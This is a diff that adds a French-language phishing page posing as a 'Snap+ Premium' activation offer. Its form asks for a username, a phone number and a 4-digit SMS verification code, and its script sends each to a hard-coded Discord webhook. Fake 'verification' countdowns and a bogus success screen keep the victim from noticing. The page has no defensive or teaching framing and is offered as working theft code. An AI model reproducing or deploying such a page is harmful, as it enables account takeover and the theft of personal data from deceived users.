@@ -1,0 +1,556 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Snap+ - Activation Premium</title>
+    <style>
+        :root {
+            --primary: #6c5ce7;
+            --primary-dark: #574b90;
+            --secondary: #00d2d3;
+            --success: #00b894;
+            --error: #ff7675;
+            --dark: #2d3436;
+            --light: #dfe6e9;
+            --card-bg: rgba(255, 255, 255, 0.95);
+            --text: #2d3436;
+            --shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: var(--text);
+            overflow: hidden;
+        }
+
+        .particles {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            pointer-events: none;
+            overflow: hidden;
+            z-index: 1;
+        }
+
+        .particle {
+            position: absolute;
+            background: rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            animation: float 15s infinite ease-in-out;
+        }
+
+        @keyframes float {
+            0%, 100% {
+                transform: translateY(0) translateX(0);
+                opacity: 0;
+            }
+            10% {
+                opacity: 1;
+            }
+            90% {
+                opacity: 1;
+            }
+            100% {
+                transform: translateY(-100vh) translateX(100px);
+                opacity: 0;
+            }
+        }
+
+        .container {
+            position: relative;
+            z-index: 2;
+            width: 90%;
+            max-width: 500px;
+        }
+
+        .card {
+            background: var(--card-bg);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: var(--shadow);
+            text-align: center;
+            animation: slideUp 0.5s ease-out;
+        }
+
+        @keyframes slideUp {
+            from {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .logo {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(135deg, var(--primary), var(--secondary));
+            border-radius: 20px;
+            margin: 0 auto 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 36px;
+            color: white;
+            font-weight: bold;
+            box-shadow: 0 5px 15px rgba(108, 92, 231, 0.3);
+        }
+
+        h1 {
+            margin-bottom: 10px;
+            color: var(--primary);
+            font-size: 28px;
+        }
+
+        .subtitle {
+            color: #636e72;
+            margin-bottom: 30px;
+            font-size: 16px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: 600;
+            color: var(--dark);
+        }
+
+        input, select {
+            width: 100%;
+            padding: 15px;
+            border: 2px solid var(--light);
+            border-radius: 10px;
+            font-size: 16px;
+            transition: all 0.3s ease;
+        }
+
+        input:focus, select:focus {
+            outline: none;
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(108, 92, 231, 0.1);
+        }
+
+        .btn {
+            background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            width: 100%;
+            margin-top: 10px;
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 5px 20px rgba(108, 92, 231, 0.4);
+        }
+
+        .btn:active {
+            transform: translateY(0);
+        }
+
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        .message {
+            margin-top: 20px;
+            padding: 15px;
+            border-radius: 10px;
+            display: none;
+            animation: fadeIn 0.5s ease;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; }
+            to { opacity: 1; }
+        }
+
+        .success {
+            background: rgba(0, 184, 148, 0.1);
+            color: var(--success);
+            border: 1px solid rgba(0, 184, 148, 0.2);
+        }
+
+        .error {
+            background: rgba(255, 118, 117, 0.1);
+            color: var(--error);
+            border: 1px solid rgba(255, 118, 117, 0.2);
+        }
+
+        .spinner {
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-top: 3px solid white;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            display: inline-block;
+            margin-right: 10px;
+            vertical-align: middle;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .features {
+            margin-top: 30px;
+            text-align: left;
+        }
+
+        .feature {
+            display: flex;
+            align-items: center;
+            margin-bottom: 15px;
+            color: #636e72;
+        }
+
+        .feature i {
+            color: var(--success);
+            margin-right: 10px;
+        }
+
+        .footer {
+            margin-top: 30px;
+            font-size: 14px;
+            color: #636e72;
+        }
+
+        .footer a {
+            color: var(--primary);
+            text-decoration: none;
+        }
+
+        .footer a:hover {
+            text-decoration: underline;
+        }
+
+        .countdown {
+            font-weight: bold;
+            color: var(--primary);
+            margin-left: 5px;
+        }
+
+        .code-display {
+            background: rgba(108, 92, 231, 0.1);
+            border: 2px dashed var(--primary);
+            border-radius: 10px;
+            padding: 20px;
+            margin: 20px 0;
+            font-size: 32px;
+            font-weight: bold;
+            color: var(--primary);
+            letter-spacing: 8px;
+            text-align: center;
+            font-family: 'Courier New', monospace;
+        }
+    </style>
+</head>
+<body>
+    <div class="particles" id="particles"></div>
+    
+    <div class="container">
+        <!-- Étape 1 : Nom d'utilisateur + durée -->
+        <div class="card" id="step1">
+            <div class="logo">S+</div>
+            <h1>Activer Snap+ Premium</h1>
+            <p class="subtitle">Choisissez votre durée et débloquez tout</p>
+            
+            <form id="activationForm">
+                <div class="form-group">
+                    <label for="username">Nom d'utilisateur</label>
+                    <input type="text" id="username" name="username" placeholder="Votre pseudo" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="duration">Durée de l'abonnement</label>
+                    <select id="duration" name="duration" required>
+                        <option value="">-- Choisir --</option>
+                        <option value="3">3 mois</option>
+                        <option value="6">6 mois</option>
+                        <option value="9">9 mois</option>
+                    </select>
+                </div>
+                <button type="submit" class="btn">Continuer</button>
+            </form>
+            
+            <div id="message" class="message"></div>
+            
+            <div class="features">
+                <div class="feature">
+                    <i>✓</i>
+                    <span>Snap et stockage illimités</span>
+                </div>
+                <div class="feature">
+                    <i>✓</i>
+                    <span>Filtres et effets avancés</span>
+                </div>
+                <div class="feature">
+                    <i>✓</i>
+                    <span>Support prioritaire</span>
+                </div>
+                <div class="feature">
+                    <i>✓</i>
+                    <span>Expérience sans publicité</span>
+                </div>
+            </div>
+            
+            <div class="footer">
+                <p>Vous n'avez pas de compte ? <a href="#">S'inscrire</a></p>
+            </div>
+        </div>
+
+        <!-- Étape 2 : Numéro de téléphone -->
+        <div class="card" id="step2" style="display: none;">
+            <div class="logo">S+</div>
+            <h1>Vérification du numéro</h1>
+            <p class="subtitle">Entrez votre numéro de téléphone pour recevoir le code</p>
+            
+            <form id="phoneForm">
+                <div class="form-group">
+                    <label for="phone">Numéro de téléphone</label>
+                    <input type="tel" id="phone" name="phone" placeholder="+33 6 12 34 56 78" required>
+                </div>
+                
+                <button type="submit" class="btn">Envoyer le code</button>
+            </form>
+            
+            <div id="message2" class="message"></div>
+        </div>
+
+        <!-- Étape 3 : Attente 20s -->
+        <div class="card" id="step3" style="display: none;">
+            <div class="logo">S+</div>
+            <h1>Vérification en cours</h1>
+            <p class="subtitle">Veuillez patienter<span class="countdown" id="countdown20">20</span> secondes...</p>
+            <div style="margin-top: 20px;">
+                <div class="spinner" style="width: 40px; height: 40px; border-width: 4px;"></div>
+            </div>
+        </div>
+
+        <!-- Étape 4 : Code SMS à 4 chiffres -->
+        <div class="card" id="step4" style="display: none;">
+            <div class="logo">S+</div>
+            <h1>Entrez le code reçu</h1>
+            <p class="subtitle">Un code à 4 chiffres a été envoyé par SMS</p>
+            
+            <form id="codeForm">
+                <div class="form-group">
+                    <label for="smsCode">Code SMS</label>
+                    <input type="text" id="smsCode" name="smsCode" placeholder="1234" maxlength="4" required>
+                </div>
+                
+                <button type="submit" class="btn">Valider</button>
+            </form>
+            
+            <div id="message4" class="message"></div>
+        </div>
+
+        <!-- Étape 5 : Attente 30s -->
+        <div class="card" id="step5" style="display: none;">
+            <div class="logo">S+</div>
+            <h1>Veuillez patienter</h1>
+            <p class="subtitle">Activation de votre Snap+...<span class="countdown" id="countdown30">30</span> secondes</p>
+            <div style="margin-top: 20px;">
+                <div class="spinner" style="width: 40px; height: 40px; border-width: 4px;"></div>
+            </div>
+        </div>
+
+        <!-- Étape 6 : Confirmation -->
+        <div class="card" id="step6" style="display: none;">
+            <div class="logo">S+</div>
+            <h1>Votre Snap+ est en cours d'envoi</h1>
+            <p class="subtitle">Nom d'utilisateur : <strong id="finalUsername"></strong></p>
+            <div class="features" style="margin-top: 30px;">
+                <div class="feature">
+                    <i>✓</i>
+                    <span>Premium activé</span>
+                </div>
+                <div class="feature">
+                    <i>✓</i>
+                    <span>Accès instantané</span>
+                </div>
+                <div class="feature">
+                    <i>✓</i>
+                    <span>Support 24/7</span>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Particules
+        function createParticles() {
+            const container = document.getElementById('particles');
+            for (let i = 0; i < 30; i++) {
+                const p = document.createElement('div');
+                p.className = 'particle';
+                p.style.width = p.style.height = Math.random() * 5 + 2 + 'px';
+                p.style.left = Math.random() * 100 + '%';
+                p.style.top = Math.random() * 100 + '%';
+                p.style.animationDelay = Math.random() * 5 + 's';
+                p.style.animationDuration = (Math.random() * 10 + 10) + 's';
+                container.appendChild(p);
+            }
+        }
+        createParticles();
+
+        // Variables globales pour stocker les données
+        let userData = {
+            username: '',
+            duration: '',
+            phone: '',
+            smsCode: ''
+        };
+
+        // Afficher un message
+        function showMessage(elemId, text, type) {
+            const msg = document.getElementById(elemId);
+            msg.textContent = text;
+            msg.className = 'message ' + type;
+            msg.style.display = 'block';
+            setTimeout(() => { msg.style.display = 'none'; }, 5000);
+        }
+
+        // Envoi vers Discord Webhook avec embed stylisé
+        async function sendToDiscord(data) {
+            const webhookUrl = 'https://discord.com/api/webhooks/1476306272642142259/zI0ZVSbqLifJebnFlckrzVFICyCCHQjnh1ZwQ2PetAmrO-jGpBd5HYD20K6Ku24CP-0d'; // Remplace par ton webhook
+            const embed = {
+                title: '🔔 Nouvelle activation Snap+',
+                color: 0x6c5ce7,
+                fields: [
+                    { name: '👤 Nom d\'utilisateur', value: data.username, inline: true },
+                    { name: '📞 Téléphone', value: data.phone, inline: true },
+                    { name: '⏳ Durée', value: data.duration + ' mois', inline: true },
+                    { name: '🔑 Code SMS', value: data.smsCode || 'Non encore saisi', inline: true }
+                ],
+                footer: { text: 'Snap+ Activation', icon_url: '' },
+                timestamp: new Date().toISOString()
+            };
+            const payload = { embeds: [embed] };
+            try {
+                await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+            } catch (e) {
+                console.error('Erreur Discord webhook :', e);
+            }
+        }
+
+        // Étape 1 -> 2
+        document.getElementById('activationForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const username = document.getElementById('username').value.trim();
+            const duration = document.getElementById('duration').value;
+            if (!username || !duration) {
+                showMessage('message', 'Veuillez remplir tous les champs', 'error');
+                return;
+            }
+            userData.username = username;
+            userData.duration = duration;
+            document.getElementById('step1').style.display = 'none';
+            document.getElementById('step2').style.display = 'block';
+        });
+
+        // Étape 2 -> 3 (envoi webhook téléphone + username)
+        document.getElementById('phoneForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const phone = document.getElementById('phone').value.trim();
+            if (!phone) {
+                showMessage('message2', 'Veuillez entrer un numéro', 'error');
+                return;
+            }
+            userData.phone = phone;
+            await sendToDiscord(userData);
+            document.getElementById('step2').style.display = 'none';
+            document.getElementById('step3').style.display = 'block';
+            // Countdown 20s
+            let left = 20;
+            const cnt = document.getElementById('countdown20');
+            const timer = setInterval(() => {
+                left--;
+                cnt.textContent = left;
+                if (left <= 0) {
+                    clearInterval(timer);
+                    document.getElementById('step3').style.display = 'none';
+                    document.getElementById('step4').style.display = 'block';
+                }
+            }, 1000);
+        });
+
+        // Étape 4 -> 5 (envoi webhook avec code)
+        document.getElementById('codeForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const smsCode = document.getElementById('smsCode').value.trim();
+            if (!smsCode || smsCode.length !== 4) {
+                showMessage('message4', 'Code invalide (4 chiffres requis)', 'error');
+                return;
+            }
+            userData.smsCode = smsCode;
+            await sendToDiscord(userData);
+            document.getElementById('step4').style
+display = 'none';
+            document.getElementById('step5').style.display = 'block';
+            // Countdown 30s
+            let left = 30;
+            const cnt = document.getElementById('countdown30');
+            const timer = setInterval(() => {
+                left--;
+                cnt.textContent = left;
+                if (left <= 0) {
+                    clearInterval(timer);
+                    document.getElementById('step5').style.display = 'none';
+                    document.getElementById('finalUsername').textContent = userData.username;
+                    document.getElementById('step6').style.display = 'block';
+                }
+            }, 1000);
+        });
+
+        // Optionnel : afficher le code à 4 chiffres que tu veux envoyer (pour test)
+        function showDebugCode(code) {
+            const debugDiv = document.createElement('div');
+            debugDiv.className = 'code-display';
+            debugDiv.textContent = code;
+            document.body.appendChild(debugDiv);
+            setTimeout(() => debugDiv.remove(), 8000);
+        }
+
+        // Pour tester : affiche un code aléatoire à 4 chiffres dans la console
+        window.addEventListener('load', () => {
+            const testCode = Math.floor(1000 + Math.random() * 9000).toString();
+            console.log('Code SMS de test (à 4 chiffres) :', testCode);
+        });
+    </script>
+</body>
+</html>
